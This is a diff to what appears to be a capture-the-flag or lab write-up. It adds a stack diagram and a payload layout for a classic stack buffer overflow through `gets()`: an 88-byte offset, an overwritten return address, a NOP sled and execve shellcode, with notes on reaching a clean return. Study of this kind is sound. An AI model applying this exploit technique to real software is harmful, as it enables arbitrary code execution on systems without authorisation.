@@ -32,6 +32,30 @@
 
 **→ Offset to the return address = 88.**
 
+### Stack diagram — frame of `auth_loop` at `gets()`
+
+```
+               ┌─────────────────────────────────┐  high addr
+               │ shellcode: execve("/bin/cat",…)  │ ◄── SHELLCODE
+               │ NOP sled  (0x200 bytes of 0x90)  │ ◄── b"\x90"*0x200   ← RET_ADDR points in here
+               ├─────────────────────────────────┤
+   rbp+0x08    │ return address            (8)    │ ◄── p64(RET_ADDR)
+               ├─────────────────────────────────┤
+   rbp+0x00    │ saved RBP                 (8)    │ ◄──┐
+               ├─────────────────────────────────┤    │ b"\x90"*88  (pad up to the ret slot)
+   rbp-0x04    │ int sid                   (4)    │ ◄──┤
+               ├─────────────────────────────────┤    │
+   rbp-0x50    │ credentials[64]          (64)    │ ◄──┘  gets() starts here, writes upward ▲
+               └─────────────────────────────────┘  low addr
+
+payload = b"\x90"*88  +  p64(RET_ADDR)  +  b"\x90"*0x200 + SHELLCODE
+          └ pad to ret ┘  └ overwrite  ┘  └ sled + code (placed above the ret slot) ┘
+```
+
+The sled + shellcode are written *above* the return slot; `RET_ADDR` is a fixed
+stack address (ASLR off) that lands somewhere in the sled, so RIP slides down into
+the shellcode wherever it hits.
+
 > Fill the padding so it **does not match** the correct answer, routing `verify_credentials` down the FAIL (else) branch.
 > (The success branch dereferences `sid`, already corrupted by the overflow, and crashes before `ret`.)
 
